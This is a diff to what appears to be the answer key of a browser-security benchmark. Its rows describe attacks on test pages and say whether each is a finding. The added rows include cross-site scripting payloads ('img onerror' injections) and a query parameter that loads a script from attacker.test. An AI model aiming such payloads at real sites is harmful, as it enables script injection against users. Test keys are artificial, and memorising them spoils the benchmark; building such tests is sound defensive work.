@@ -1,5 +1,5 @@
 {
-  "about": "What a solver has to say of the pages beside this file. Each row is one attack: the attacker's page takes its steps, and `verdict` says whether the attack is a finding. `open` navigates the window the attacker opened, whose name is `name` if the step has one, `post` sends a message to it, or to its frame number `frame`. The attacker's server answers a request for `/reply-` and the row's id with `serve`. `surface` says whether an attacker has a part in a request of the page, which is no finding. W is the witness, which reports to the attacker's page; `check.mjs` performs every row in real Chrome. `headers` are those that a page is served with.",
+  "about": "What a solver has to say of the pages beside this file. Each row is one attack: the attacker's page takes its steps, and `verdict` says whether the attack is a finding. `open` navigates the window the attacker opened, whose name is `name` if the step has one, `post` sends a message to it, or to its frame number `frame`. The attacker's server answers a request for `/reply-` and the row's id with `serve`. `opener` says that the page asks who opened it. `surface` says whether an attacker has a part in a request of the page, which is no finding. W is the witness, which reports to the attacker's page; `check.mjs` performs every row in real Chrome. `headers` are those that a page is served with.",
   "headers": {
     "apart-name.html": { "Cross-Origin-Opener-Policy": "same-origin" },
     "apart-name-reports.html": { "Cross-Origin-Opener-Policy-Report-Only": "same-origin" },
@@ -141,7 +141,7 @@
     { "id": "address-post", "verdict": "none", "surface": false,
       "steps": [{ "open": "http://page.test/address-post.html?q=2" }],
       "why": "the page tells its address of every visit: nobody's part" },
-    { "id": "opener-listens", "verdict": "finding", "sink": "eval",
+    { "id": "opener-listens", "verdict": "finding", "sink": "eval", "opener": true,
       "steps": [{ "open": "http://page.test/opener-listens.html" }, { "post": "W" }],
       "why": "the page listens where somebody opened it, as the attacker's window did" },
     { "id": "opener-none", "verdict": "none",
@@ -153,6 +153,14 @@
     { "id": "source-own", "verdict": "none",
       "steps": [{ "open": "http://page.test/source-own.html" }, { "post": "W" }],
       "why": "it hears its own frame alone, and the attacker's window is none" },
+    { "id": "query-json", "verdict": "finding", "sink": "script.src",
+      "serve": "W",
+      "steps": [{ "open": "http://page.test/query-json.html?opts=%7B%22plugin%22:%22http://attacker.test/reply-query-json%22%7D" }],
+      "why": "a parameter is JSON, and a member of it says which script the page loads" },
+    { "id": "query-json-own", "verdict": "none",
+      "serve": "W",
+      "steps": [{ "open": "http://page.test/query-json-own.html?opts=%7B%22plugin%22:%22http://attacker.test/reply-query-json-own%22%7D" }],
+      "why": "it loads none but those of its own origin" },
     { "id": "query-split", "verdict": "finding", "sink": "innerHTML",
       "steps": [{ "open": "http://page.test/query-split.html?q=%3Cimg%20src%3Dx%20onerror%3D%22W%22%3E" }],
       "why": "the page parts the pair at its = and decodes the value behind that, so the attack's own = is an escape" },
@@ -170,6 +178,12 @@
       "why": "the page compares each letter with many names, and shows the text whatever comes of that" },
     { "id": "hash-compared-kept", "verdict": "none",
       "steps": [{ "open": "http://page.test/hash-compared-kept.html#%3Cimg%20src=x%20onerror=%22W%22%3E" }],
-      "why": "it shows only what has its letters in one of the names, and no name has a <" }
+      "why": "it shows only what has its letters in one of the names, and no name has a <" },
+    { "id": "path-decoded", "verdict": "finding", "sink": "innerHTML",
+      "steps": [{ "open": "http://page.test/path-decoded.html/%3Cimg%20src=x%20onerror=%22W%22%3E" }],
+      "why": "the server has this page for every path below it, and the page shows a part of the path decoded" },
+    { "id": "path-shown", "verdict": "none",
+      "steps": [{ "open": "http://page.test/path-shown.html/%3Cimg%20src=x%20onerror=%22W%22%3E" }],
+      "why": "it shows it as the address spells it" }
   ]
 }
